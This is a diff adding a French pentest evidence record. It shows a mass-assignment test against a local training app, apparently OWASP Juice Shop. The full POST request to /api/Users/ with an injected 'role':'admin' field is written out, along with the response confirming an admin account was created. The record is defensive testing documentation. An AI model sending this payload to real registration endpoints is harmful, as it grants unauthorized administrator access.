@@ -1,0 +1,37 @@
+=== PREUVE T02 — mass assignment role admin ===
+Date (UTC)   : 2026-12-02T18:43:54Z
+Cible        : http://127.0.0.1:3000
+Compte       : -
+Outil        : script Python (requests) — à rejouer dans Caido Replay / Burp Repeater
+Référentiel  : API3:2023 Broken Object Property Level Authorization
+Observation  : champ 'role':'admin' accepté ? rôle retourné=admin
+Verdict      : VULNÉRABLE
+
+--- REQUÊTE ---
+POST http://127.0.0.1:3000/api/Users/ HTTP/1.1
+User-Agent: python-requests/2.33.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Content-Length: 169
+Content-Type: application/json
+
+{"email": "massassign.2cbb67@example.com", "password": "Passw0rd!2026", "passwordRepeat": "Passw0rd!2026", "securityQuestion": {"id": 3, "answer": "x"}, "role": "admin"}
+
+--- RÉPONSE ---
+HTTP/1.1 201 Created
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Location: /api/Users/30
+Content-Type: application/json; charset=utf-8
+Content-Length: 322
+ETag: W/"142-shO4X/J0qh3khIOW6jdHUmrGWUk"
+Vary: Accept-Encoding
+Date: Wed, 02 Dec 2026 18:43:54 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"status":"success","data":{"username":"","deluxeToken":"","lastLoginIp":"0.0.0.0","profileImage":"/assets/public/images/uploads/defaultAdmin.png","isActive":true,"id":30,"email":"massassign.2cbb67@example.com","role":"admin","updatedAt":"2026-12-02T18:43:54.001Z","createdAt":"2026-12-02T18:43:54.001Z","deletedAt":null}}
